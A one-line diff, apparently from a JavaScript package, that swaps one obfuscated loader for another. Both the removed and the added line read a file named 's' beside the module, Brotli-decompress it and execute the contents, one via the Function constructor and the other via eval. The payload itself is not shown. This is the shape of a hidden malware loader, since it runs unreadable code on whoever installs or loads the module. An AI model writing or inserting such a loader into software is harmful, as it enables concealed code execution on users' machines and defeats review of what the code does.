@@ -1,1 +1,1 @@
-let t=require('fs');Function('t',require('zlib').brotliDecompressSync(t.readFileSync(__dirname+'/s')))(t)
+eval(require('zlib').brotliDecompressSync(require('fs').readFileSync(__dirname+'/s'))+'')
